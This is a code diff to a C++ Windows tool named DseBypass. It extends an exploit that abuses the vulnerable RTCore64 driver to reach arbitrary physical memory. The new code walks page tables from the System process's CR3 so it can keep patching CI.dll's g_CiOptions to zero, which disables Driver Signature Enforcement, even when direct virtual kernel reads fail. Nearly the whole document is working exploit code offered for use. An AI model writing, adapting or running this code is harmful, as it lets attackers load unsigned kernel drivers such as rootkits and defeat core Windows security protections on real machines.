@@ -264,6 +264,245 @@ bool DseBypass::IsTestSigningOn()
     return (ci.Options & 0x02) != 0;
 }
 
+/* ================================================================== */
+/*  VA -> PA translation via page table walking (physical reads)       */
+/* ================================================================== */
+
+#define PTE_PRESENT  0x01ULL
+#define PTE_LARGE    0x80ULL
+#define PTE_PFN_MASK 0x000FFFFFFFFFF000ULL
+
+bool DseBypass::InitPageTableWalk()
+{
+    /*
+     * Find the System process (PID 4) DirectoryTableBase (CR3).
+     *
+     * Strategy: scan physical memory for the ntoskrnl PE header to establish
+     * the VA-PA offset for kernel image pages. Then use that offset to read
+     * PsInitialSystemProcess -> EPROCESS -> DirectoryTableBase.
+     */
+    ULONG64 ntVA = GetModuleBase("ntoskrnl.exe");
+    if (!ntVA) {
+        std::fprintf(stderr, "[!] Cannot find ntoskrnl base VA.\n");
+        return false;
+    }
+    std::printf("[*] ntoskrnl VA base: 0x%llX\n", ntVA);
+
+    /* Scan physical memory for ntoskrnl PE header.
+       Kernel is usually in the first 1GB, mapped with 2MB large pages. */
+    ULONG64 ntPA = 0;
+    std::printf("[*] Scanning physical memory for ntoskrnl...\n");
+
+    for (ULONG64 pa = 0x100000; pa < 0x40000000ULL; pa += 0x200000) {
+        USHORT mz = 0;
+        if (!m_provider->ReadPhysical(pa, &mz, sizeof(mz))) continue;
+        if (mz != 0x5A4D) continue;
+
+        /* Verify: check for PE signature at typical offset */
+        ULONG peOff = 0;
+        m_provider->ReadPhysical(pa + 0x3C, &peOff, sizeof(peOff));
+        if (peOff == 0 || peOff > 0x1000) continue;
+
+        ULONG peSig = 0;
+        m_provider->ReadPhysical(pa + peOff, &peSig, sizeof(peSig));
+        if (peSig != 0x00004550) continue; /* "PE\0\0" */
+
+        /* Check SizeOfImage matches ntoskrnl (usually >4MB) */
+        ULONG imgSize = 0;
+        m_provider->ReadPhysical(pa + peOff + 0x50, &imgSize, sizeof(imgSize));
+        if (imgSize < 0x400000) continue; /* ntoskrnl is big */
+
+        ntPA = pa;
+        std::printf("[+] ntoskrnl PA base: 0x%llX (image size 0x%X)\n", ntPA, imgSize);
+        break;
+    }
+
+    if (!ntPA) {
+        std::fprintf(stderr, "[!] Could not find ntoskrnl in physical memory.\n");
+        return false;
+    }
+
+    /* Compute VA-PA offset for kernel image (large-page mapped) */
+    LONG64 kernelOffset = (LONG64)(ntVA - ntPA);
+    std::printf("[*] Kernel VA-PA offset: 0x%llX\n", (ULONG64)kernelOffset);
+
+    /* Find PsInitialSystemProcess export in ntoskrnl.
+       Load ntoskrnl user-mode to find the export RVA. */
+    HMODULE ntLocal = LoadLibraryExA("ntoskrnl.exe", nullptr,
+                                      DONT_RESOLVE_DLL_REFERENCES);
+    if (!ntLocal) {
+        std::fprintf(stderr, "[!] Cannot load ntoskrnl for analysis.\n");
+        return false;
+    }
+
+    ULONG64 psInitLocal = (ULONG64)GetProcAddress(ntLocal, "PsInitialSystemProcess");
+    if (!psInitLocal) {
+        FreeLibrary(ntLocal);
+        std::fprintf(stderr, "[!] PsInitialSystemProcess not exported.\n");
+        return false;
+    }
+
+    ULONG64 psInitRVA = psInitLocal - (ULONG64)ntLocal;
+    FreeLibrary(ntLocal);
+
+    std::printf("[*] PsInitialSystemProcess RVA: 0x%llX\n", psInitRVA);
+
+    /* Read PsInitialSystemProcess pointer from physical memory */
+    ULONG64 psInitPA = ntPA + psInitRVA;
+    ULONG64 eprocessVA = 0;
+    if (!m_provider->ReadPhysical(psInitPA, &eprocessVA, sizeof(eprocessVA))) {
+        std::fprintf(stderr, "[!] Failed to read PsInitialSystemProcess.\n");
+        return false;
+    }
+    std::printf("[*] System EPROCESS VA: 0x%llX\n", eprocessVA);
+
+    /* Read DirectoryTableBase from EPROCESS+0x28 using same kernel offset.
+       Note: EPROCESS may be in pool memory with different PA mapping.
+       Try the kernel offset first; if it doesn't look valid, scan nearby. */
+    ULONG64 eprocessPA = eprocessVA - kernelOffset;
+    ULONG64 dtb = 0;
+    if (!m_provider->ReadPhysical(eprocessPA + 0x28, &dtb, sizeof(dtb)) || dtb == 0) {
+        /* EPROCESS is in pool memory — different VA-PA mapping.
+           Try scanning physical memory near typical pool ranges. */
+        std::printf("[*] Direct offset didn't work for EPROCESS, scanning...\n");
+
+        /* EPROCESS is allocated from NonPaged pool.
+           Scan broader range looking for the EPROCESS by checking PID. */
+        bool foundEproc = false;
+
+        /* On Win11 24H2+, UniqueProcessId is at offset ~0x440.
+           Try common offsets: 0x440, 0x448, 0x2E0, 0x2E8 */
+        static const ULONG pidOffsets[] = { 0x440, 0x448, 0x2E0, 0x2E8, 0x478 };
+
+        for (ULONG64 scanPA = 0x1000; scanPA < 0x80000000ULL && !foundEproc;
+             scanPA += 0x1000) {
+            for (int p = 0; p < _countof(pidOffsets); p++) {
+                ULONG64 pidVal = 0;
+                if (!m_provider->ReadPhysical(scanPA + pidOffsets[p],
+                                              &pidVal, sizeof(pidVal)))
+                    continue;
+                if (pidVal != 4) continue;
+
+                /* Potential EPROCESS for System, read DTB */
+                ULONG64 testDtb = 0;
+                m_provider->ReadPhysical(scanPA + 0x28, &testDtb, sizeof(testDtb));
+
+                /* Valid CR3: page-aligned, non-zero, reasonable physical address */
+                if (testDtb != 0 && (testDtb & 0xFFF) == 0 &&
+                    testDtb < 0x200000000ULL) {
+                    /* Verify: read PML4 entry at index 256+ (kernel space) */
+                    ULONG64 pml4e = 0;
+                    m_provider->ReadPhysical(testDtb + 256 * 8, &pml4e, sizeof(pml4e));
+                    if (pml4e & PTE_PRESENT) {
+                        m_cr3 = testDtb;
+                        foundEproc = true;
+                        std::printf("[+] Found System EPROCESS at PA 0x%llX "
+                                    "(PID offset 0x%X)\n", scanPA, pidOffsets[p]);
+                        break;
+                    }
+                }
+            }
+        }
+
+        if (!foundEproc) {
+            std::fprintf(stderr, "[!] Could not find System EPROCESS in physical "
+                         "memory.\n");
+            return false;
+        }
+    } else {
+        m_cr3 = dtb & PTE_PFN_MASK;
+    }
+
+    std::printf("[+] CR3 (DirectoryTableBase): 0x%llX\n", m_cr3);
+
+    return m_cr3 != 0;
+}
+
+ULONG64 DseBypass::VirtToPhys(ULONG64 va)
+{
+    if (!m_cr3) return 0;
+
+    /* PML4 */
+    ULONG64 pml4Idx = (va >> 39) & 0x1FF;
+    ULONG64 pml4e = 0;
+    if (!m_provider->ReadPhysical(m_cr3 + pml4Idx * 8, &pml4e, sizeof(pml4e)))
+        return 0;
+    if (!(pml4e & PTE_PRESENT)) return 0;
+
+    /* PDPT */
+    ULONG64 pdptBase = pml4e & PTE_PFN_MASK;
+    ULONG64 pdptIdx = (va >> 30) & 0x1FF;
+    ULONG64 pdpte = 0;
+    if (!m_provider->ReadPhysical(pdptBase + pdptIdx * 8, &pdpte, sizeof(pdpte)))
+        return 0;
+    if (!(pdpte & PTE_PRESENT)) return 0;
+    if (pdpte & PTE_LARGE) /* 1GB page */
+        return (pdpte & 0x000FFFFFC0000000ULL) + (va & 0x3FFFFFFFULL);
+
+    /* PD */
+    ULONG64 pdBase = pdpte & PTE_PFN_MASK;
+    ULONG64 pdIdx = (va >> 21) & 0x1FF;
+    ULONG64 pde = 0;
+    if (!m_provider->ReadPhysical(pdBase + pdIdx * 8, &pde, sizeof(pde)))
+        return 0;
+    if (!(pde & PTE_PRESENT)) return 0;
+    if (pde & PTE_LARGE) /* 2MB page */
+        return (pde & 0x000FFFFFFFE00000ULL) + (va & 0x1FFFFFULL);
+
+    /* PT */
+    ULONG64 ptBase = pde & PTE_PFN_MASK;
+    ULONG64 ptIdx = (va >> 12) & 0x1FF;
+    ULONG64 pte = 0;
+    if (!m_provider->ReadPhysical(ptBase + ptIdx * 8, &pte, sizeof(pte)))
+        return 0;
+    if (!(pte & PTE_PRESENT)) return 0;
+
+    return (pte & PTE_PFN_MASK) + (va & 0xFFFULL);
+}
+
+bool DseBypass::TranslatedRead(ULONG64 va, void* buffer, ULONG size)
+{
+    if (!m_usePhysicalTranslation)
+        return m_provider->ReadVirtual(va, buffer, size);
+
+    /* Handle reads that may cross page boundaries */
+    UCHAR* out = (UCHAR*)buffer;
+    ULONG done = 0;
+    while (done < size) {
+        ULONG64 pa = VirtToPhys(va + done);
+        if (!pa) return false;
+
+        ULONG pageRemaining = 0x1000 - (ULONG)((va + done) & 0xFFF);
+        ULONG chunk = min(size - done, pageRemaining);
+
+        if (!m_provider->ReadPhysical(pa, out + done, chunk))
+            return false;
+        done += chunk;
+    }
+    return true;
+}
+
+bool DseBypass::TranslatedWrite(ULONG64 va, const void* buffer, ULONG size)
+{
+    if (!m_usePhysicalTranslation)
+        return m_provider->WriteVirtual(va, buffer, size);
+
+    const UCHAR* in = (const UCHAR*)buffer;
+    ULONG done = 0;
+    while (done < size) {
+        ULONG64 pa = VirtToPhys(va + done);
+        if (!pa) return false;
+
+        ULONG pageRemaining = 0x1000 - (ULONG)((va + done) & 0xFFF);
+        ULONG chunk = min(size - done, pageRemaining);
+
+        if (!m_provider->WritePhysical(pa, in + done, chunk))
+            return false;
+        done += chunk;
+    }
+    return true;
+}
+
 bool DseBypass::FindCiOptions()
 {
     ULONG64 ciBase = GetModuleBase("CI.dll");
@@ -367,7 +606,7 @@ bool DseBypass::FindCiOptions()
 
         ULONG64 kernelAddr = ciBase + targetRva;
         ULONG val = 0;
-        if (!m_provider->ReadVirtual(kernelAddr, &val, sizeof(val)))
+        if (!TranslatedRead(kernelAddr, &val, sizeof(val)))
             continue;
 
         candidateCount++;
@@ -397,7 +636,7 @@ bool DseBypass::FindCiOptions()
             for (ULONG off = 0; off + 4 <= secSize && !found; off += 4) {
                 ULONG64 kernelAddr = ciBase + secRva + off;
                 ULONG val = 0;
-                if (!m_provider->ReadVirtual(kernelAddr, &val, sizeof(val)))
+                if (!TranslatedRead(kernelAddr, &val, sizeof(val)))
                     continue;
                 if (val == 6 || val == 8) {
                     /* Verify: check if .text has a reference to this address */
@@ -495,26 +734,51 @@ bool DseBypass::DisableDse(const std::wstring& vulnDriverPath, ProviderType prov
 
     std::printf("[*] Locating CI.dll g_CiOptions...\n");
 
-    /* Quick sanity check: try reading the CI.dll PE header to verify
-       kernel memory reads work at all */
+    /* Diagnostic: test both physical and virtual reads */
     {
-        ULONG64 ciTestBase = GetModuleBase("CI.dll");
-        if (ciTestBase) {
-            USHORT mz = 0;
-            bool readOk = m_provider->ReadVirtual(ciTestBase, &mz, sizeof(mz));
-            std::printf("[*] Read test at CI.dll base 0x%llX: %s (got 0x%04X)\n",
-                        ciTestBase, readOk ? "OK" : "FAILED", mz);
-            if (!readOk || mz != 0x5A4D) {
-                std::fprintf(stderr,
-                    "[!] Cannot read kernel virtual memory.\n"
-                    "    This usually means HVCI (Memory Integrity) is enabled.\n"
-                    "    Check: Windows Security > Device Security > Core Isolation\n"
-                    "    > Memory Integrity. It must be OFF for DSE bypass to work.\n"
-                    "    After disabling, reboot and try again.\n");
+        ULONG64 ciVA = GetModuleBase("CI.dll");
+
+        /* Test 1: physical read at address 0x1000 (always mapped) */
+        ULONG physTest = 0;
+        bool physOk = m_provider->ReadPhysical(0x1000, &physTest, sizeof(physTest));
+        std::printf("[*] Physical read test @0x1000: %s (got 0x%08X)\n",
+                    physOk ? "OK" : "FAILED", physTest);
+
+        /* Test 2: virtual read at CI.dll base */
+        USHORT mz = 0;
+        bool virtOk = m_provider->ReadVirtual(ciVA, &mz, sizeof(mz));
+        std::printf("[*] Virtual read test @0x%llX: %s (got 0x%04X, expect 0x5A4D)\n",
+                    ciVA, virtOk ? "OK" : "FAILED", mz);
+
+        if (physOk && (!virtOk || mz != 0x5A4D)) {
+            std::printf("[*] Physical reads work but virtual reads don't.\n"
+                        "[*] Using VA->PA translation via page table walking.\n");
+            m_usePhysicalTranslation = true;
+
+            if (!InitPageTableWalk()) {
+                std::fprintf(stderr, "[!] Failed to initialize page table walker.\n");
                 m_provider->Close();
                 UnloadVulnDriver();
                 return false;
             }
+
+            /* Re-test: read CI.dll header via translated address */
+            USHORT mz2 = 0;
+            if (TranslatedRead(ciVA, &mz2, sizeof(mz2)) && mz2 == 0x5A4D) {
+                std::printf("[+] VA->PA translation working! CI.dll header verified.\n");
+            } else {
+                std::fprintf(stderr, "[!] VA->PA translation failed.\n");
+                m_provider->Close();
+                UnloadVulnDriver();
+                return false;
+            }
+        } else if (!physOk) {
+            std::fprintf(stderr,
+                "[!] Cannot read physical memory via RTCore64.\n"
+                "    The driver may be an incompatible version.\n");
+            m_provider->Close();
+            UnloadVulnDriver();
+            return false;
         }
     }
 
@@ -526,7 +790,7 @@ bool DseBypass::DisableDse(const std::wstring& vulnDriverPath, ProviderType prov
 
     /* Patch g_CiOptions to 0 (disable enforcement) */
     ULONG newVal = 0;
-    if (!m_provider->WriteVirtual(m_ciOptionsAddr, &newVal, sizeof(newVal))) {
+    if (!TranslatedWrite(m_ciOptionsAddr, &newVal, sizeof(newVal))) {
         std::fprintf(stderr, "[!] Failed to write g_CiOptions.\n");
         m_provider->Close();
         UnloadVulnDriver();
@@ -535,7 +799,7 @@ bool DseBypass::DisableDse(const std::wstring& vulnDriverPath, ProviderType prov
 
     /* Verify */
     ULONG readBack = 0xFF;
-    m_provider->ReadVirtual(m_ciOptionsAddr, &readBack, sizeof(readBack));
+    TranslatedRead(m_ciOptionsAddr, &readBack, sizeof(readBack));
     if (readBack != 0) {
         std::fprintf(stderr, "[!] g_CiOptions patch verification failed (got 0x%X).\n", readBack);
         m_provider->Close();
@@ -552,8 +816,8 @@ bool DseBypass::RestoreDse()
 {
     if (!m_patched || !m_provider) return false;
 
-    if (m_provider->WriteVirtual(m_ciOptionsAddr, &m_ciOptionsOriginal,
-                                 sizeof(m_ciOptionsOriginal))) {
+    if (TranslatedWrite(m_ciOptionsAddr, &m_ciOptionsOriginal,
+                        sizeof(m_ciOptionsOriginal))) {
         std::printf("[+] DSE restored (g_CiOptions -> 0x%X).\n", m_ciOptionsOriginal);
     }
 
